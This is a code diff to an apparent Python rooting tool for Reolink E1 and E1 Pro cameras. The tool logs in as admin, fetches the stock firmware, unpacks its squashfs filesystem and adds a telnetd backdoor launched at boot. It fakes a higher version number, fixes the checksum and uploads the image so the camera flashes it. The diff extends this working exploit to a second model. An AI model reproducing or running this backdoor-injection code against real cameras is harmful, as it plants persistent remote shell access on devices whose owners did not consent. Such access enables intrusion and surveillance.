@@ -39,11 +39,17 @@ import zlib
 from Crypto.Cipher import AES
 
 HERE = os.path.dirname(os.path.abspath(__file__))
-APP_OFF, APP_SIZE = 0xfe25e0, 0xa20000
-# UBI geometry of the app volume: 128 KiB erase block, 4 KiB header per block.
+# UBI geometry of the E1 Pro app volume: 128 KiB erase block, 4 KiB header per block.
 PEB, DATA = 131072, 4096
 LEB = PEB - DATA
-NEWVER = "4419_8888888888"
+# Pak layouts. The header CRC covers the file from the first section to the end,
+# then u32(2), then the header records up to crc_hdr_end.
+#   app:    E1 Pro -- UBI `app` volume (loader, fdt, uboot, kernel, rootfs, app)
+#   rootfs: E1     -- plain squashfs `rootfs` (uboot, kernel, rootfs)
+LAYOUTS = {
+    "app":    {"crc_from": 0x728, "crc_hdr_end": 0x34C},
+    "rootfs": {"crc_from": 0x584, "crc_hdr_end": 0x28C},
+}
 MAGIC = bytes.fromhex("f0debc0a")
 XML_KEY = [0x1F, 0x2D, 0x3C, 0x4B, 0x5A, 0x69, 0x78, 0xFF]
 AES_IV = b"0123456789abcdef"
@@ -113,12 +119,25 @@ def rawcrc(d):
     return zlib.crc32(d, 0xffffffff) ^ 0xffffffff
 
 
-def build(orig, app, out):
+def pak_layout(data):
+    """Return (layout, section) for a stock pak: app (E1 Pro) or rootfs (E1)."""
+    secs = sections(data)
+    for name in ("app", "rootfs"):
+        for s in secs:
+            if s[0] == name:
+                return name, s
+    raise SystemExit("no app/rootfs section in the pak")
+
+
+def build(orig, img, out, layout, sec):
     d = bytearray(open(orig, "rb").read())
-    img = open(app, "rb").read()
-    assert len(img) <= APP_SIZE, "app image too large"
-    d[APP_OFF:APP_OFF + APP_SIZE] = img + b"\xff" * (APP_SIZE - len(img))
-    c = rawcrc(bytes(d[0x728:]) + struct.pack("<I", 2) + bytes(d[0xC:0x34C]))
+    blob = open(img, "rb").read()
+    off, size = sec[2], sec[3]
+    assert len(blob) <= size, "section image too large"
+    d[off:off + size] = blob + b"\xff" * (size - len(blob))
+    lo = LAYOUTS[layout]
+    c = rawcrc(bytes(d[lo["crc_from"]:]) + struct.pack("<I", 2) +
+               bytes(d[0xC:lo["crc_hdr_end"]]))
     struct.pack_into("<I", d, 4, c)
     open(out, "wb").write(d)
     print(f"wrote {out} ({len(d)} bytes, crc {c:08x})")
@@ -155,46 +174,97 @@ def build_ttd():
     return ttd
 
 
-def inject(tree):
-    """Add the backdoor, start it at boot, bump the version so the updater flashes."""
-    shutil.copy(build_ttd(), os.path.join(tree, "ttd"))
-    os.chmod(os.path.join(tree, "ttd"), 0o755)
+def bump_version(ver):
+    """Next fake version above `ver`: 4417_2412122130 -> 4419_8888888888."""
+    try:
+        num = int(ver.split("_")[0])
+    except (ValueError, IndexError):
+        num = 4000
+    return f"{num + 2}_8888888888"
 
-    boot = os.path.join(tree, "vg_boot.sh")
+
+def app_dir(tree):
+    """The directory holding vg_boot.sh: the squashfs root or /mnt/app."""
+    for cand in (tree, os.path.join(tree, "mnt", "app")):
+        if os.path.exists(os.path.join(cand, "vg_boot.sh")):
+            return cand
+    for dp, _, fs in os.walk(tree):
+        if "vg_boot.sh" in fs:
+            return dp
+    raise SystemExit("vg_boot.sh not found in the squashfs")
+
+
+def squashfs_params(sq):
+    """Compression name, level (or None) and block size of a squashfs image."""
+    out = subprocess.run(["unsquashfs", "-s", sq], capture_output=True, text=True).stdout
+    comp, level, block = "gzip", None, "131072"
+    for line in out.splitlines():
+        s = line.strip()
+        if s.startswith("Compression "):
+            comp = s.split()[1]
+        elif s.lower().startswith("compression-level"):
+            level = s.split()[1]
+        elif s.startswith("Block size "):
+            block = s.split()[2]
+    return comp, level, block
+
+
+def inject(base, newver):
+    """Add the backdoor, start it at boot, bump the version so the updater flashes."""
+    shutil.copy(build_ttd(), os.path.join(base, "ttd"))
+    os.chmod(os.path.join(base, "ttd"), 0o755)
+
+    boot = os.path.join(base, "vg_boot.sh")
     lines = open(boot).read().splitlines()
     if not any("/mnt/app/ttd" in ln for ln in lines):
         lines.insert(0, "/mnt/app/ttd &")
         open(boot, "w").write("\n".join(lines) + "\n")
 
-    open(os.path.join(tree, "version_file"), "w").write(NEWVER)
-    vj = os.path.join(tree, "version.json")
+    open(os.path.join(base, "version_file"), "w").write(newver)
+    vj = os.path.join(base, "version.json")
     if os.path.exists(vj):
         v = json.load(open(vj))
-        v["main_ver"] = NEWVER
+        v["main_ver"] = newver
         for f in v.get("files", []):
-            if f.get("id") == "app":
-                f["ver"] = "v3.1.0." + NEWVER
+            if f.get("id") in ("app", "rootfs"):
+                prefix = f.get("ver", "").rsplit(".", 1)[0]
+                f["ver"] = (prefix + "." if prefix else "") + newver
         json.dump(v, open(vj, "w"), indent=4)
 
 
 def build_pwn(stock, out):
-    """Rebuild the stock pak's app partition with the telnetd backdoor."""
+    """Rebuild the stock pak's app/rootfs with the telnetd backdoor.
+
+    Returns the fake version string put into the pak.
+    """
     wd = tempfile.mkdtemp(prefix="re0link_")
     try:
         data = open(stock, "rb").read()
-        app = next(s for s in sections(data) if s[0] == "app")
-        ubi = data[app[2]:app[2] + app[3]]
-        sq = os.path.join(wd, "app.squashfs")
-        open(sq, "wb").write(ubi_to_squashfs(ubi))
+        layout, sec = pak_layout(data)
+        blob = data[sec[2]:sec[2] + sec[3]]
+        sq = os.path.join(wd, "orig.squashfs")
+        open(sq, "wb").write(ubi_to_squashfs(blob) if blob[:4] in (b"UBI#", b"UBI!") else blob)
         tree = os.path.join(wd, "tree")
         subprocess.run(["unsquashfs", "-q", "-n", "-d", tree, sq], check=True)
-        inject(tree)
+        base = app_dir(tree)
+        vf = os.path.join(base, "version_file")
+        ver = open(vf).read().strip() if os.path.exists(vf) else "4000_0000000000"
+        newver = bump_version(ver)
+        inject(base, newver)
+        comp, level, block = squashfs_params(sq)
         new_sq = os.path.join(wd, "new.squashfs")
-        subprocess.run(["mksquashfs", tree, new_sq, "-comp", "gzip", "-b", "16384",
-                        "-all-root", "-noappend", "-quiet"], check=True)
-        new_ubi = os.path.join(wd, "new.ubi")
-        squashfs_to_ubi(new_sq, new_ubi)
-        build(stock, new_ubi, out)
+        args = ["mksquashfs", tree, new_sq, "-comp", comp]
+        if level:
+            args += ["-Xcompression-level", level]
+        args += ["-b", block, "-all-root", "-noappend", "-quiet"]
+        subprocess.run(args, check=True)
+        if layout == "app":
+            new_ubi = os.path.join(wd, "new.ubi")
+            squashfs_to_ubi(new_sq, new_ubi)
+            build(stock, new_ubi, out, layout, sec)
+        else:
+            build(stock, new_sq, out, layout, sec)
+        return newver
     finally:
         shutil.rmtree(wd, ignore_errors=True)
 
@@ -398,10 +468,10 @@ def download_stock_pak(hardware, model, dest_dir):
         return z.extract(pak_name, dest_dir)
 
 
-def pwn_name(stock):
+def pwn_name(stock, newver):
     """Bump the stock pak filename's version so the updater flashes it."""
     parts = os.path.basename(stock).split(".")
-    parts[1] = NEWVER
+    parts[1] = newver
     return ".".join(parts)
 
 
@@ -456,19 +526,21 @@ def cmd_tls(args):
 def cmd_root(args):
     ip = args[0]
     stock = args[1] if len(args) > 1 else None
+    password = os.environ.get("REOLINK_PASSWORD", "")
     bc = Baichuan(ip)
     bc.connect()
     try:
-        bc.login("admin", "")
+        bc.login("admin", password)
         info = bc.send(80, enc_type="aes")
         with tempfile.TemporaryDirectory(prefix="re0link_") as wd:
             if stock is None:
                 stock = download_stock_pak(xml_value(info, "hardwareVersion"),
                                            xml_value(info, "name"), wd)
             pwn = os.path.join(wd, "pwn.pak")
-            build_pwn(stock, pwn)
-            print(f"uploading as {pwn_name(stock)}")
-            bc.upload_firmware(open(pwn, "rb").read(), pwn_name(stock))
+            newver = build_pwn(stock, pwn)
+            name = pwn_name(stock, newver)
+            print(f"uploading as {name}")
+            bc.upload_firmware(open(pwn, "rb").read(), name)
     finally:
         bc.close()
     print("upload done; camera flashes and reboots on its own")
@@ -480,7 +552,7 @@ def cmd_probe(args):
     bc = Baichuan(args[0])
     bc.connect()
     try:
-        bc.login("admin", "")
+        bc.login("admin", os.environ.get("REOLINK_PASSWORD", ""))
         print(bc.send(80, enc_type="aes"))
     finally:
         bc.close()
